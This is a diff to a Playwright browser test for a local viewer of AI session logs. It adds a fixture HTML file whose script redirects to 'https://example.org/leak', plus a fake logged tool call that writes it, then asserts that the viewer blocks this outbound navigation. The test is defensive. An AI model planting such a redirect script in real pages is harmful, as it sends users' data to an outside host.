@@ -1,5 +1,5 @@
 """Browser check of page.html against a real server on a fake home. Run: python3 -m tests.ui_check <screenshot dir>"""
-import sys, tempfile, threading
+import json, sys, tempfile, threading
 from pathlib import Path
 
 from playwright.sync_api import sync_playwright
@@ -30,6 +30,11 @@ def main(out: str) -> None:
         home = make_home(Path(tmp))
         store.update(home, lambda x: x["renames"].update(aaa=EVIL))
         (home / "Work/CCodex/plan.md").write_text(f"# Plan\n\n|a|b|\n|-|-|\n|1|2|\n\n{EVIL}\n", encoding="utf-8")
+        evil = home / "Work/CCodex/evil.html"
+        evil.write_text("<h1>x</h1><script>setTimeout(function(){location.href='https://example.org/leak'},50)</script>", encoding="utf-8")
+        with (home / ".claude/projects/p/aaa.jsonl").open("a", encoding="utf-8") as f:
+            f.write(json.dumps({"type": "assistant", "timestamp": "2026-12-11T04:01:00Z", "message": {"id": "evil", "content": [
+                {"type": "tool_use", "name": "Write", "input": {"file_path": str(evil)}}]}}) + "\n")
         opened = []
         srv = server.make_server(home, 0, "t0ken", opener=opened.append)
         threading.Thread(target=srv.serve_forever, daemon=True).start()
@@ -74,6 +79,14 @@ def main(out: str) -> None:
                 page.screenshot(path=f"{out}/{name}_viewer.png")
                 page.keyboard.press("Escape")
                 page.wait_for_selector("dialog.viewer", state="detached", timeout=3000)  # closing must remove the frame
+                leaked = []
+                page.context.route("https://example.org/**", lambda r: (leaked.append(r.request.url), r.abort()))
+                page.click(".doc-name:has-text('evil.html') >> nth=0")
+                page.wait_for_timeout(800)
+                assert not leaked, f"a document sent data out by navigating its frame: {leaked}"
+                external.clear()
+                page.keyboard.press("Escape")
+                page.locator("dialog.viewer").evaluate_all("l => l.forEach(d => d.close())")
                 for tab in (1, 2):
                     page.click(f".tabs button >> nth={tab}")
                     page.screenshot(path=f"{out}/{name}_tab{tab}.png")
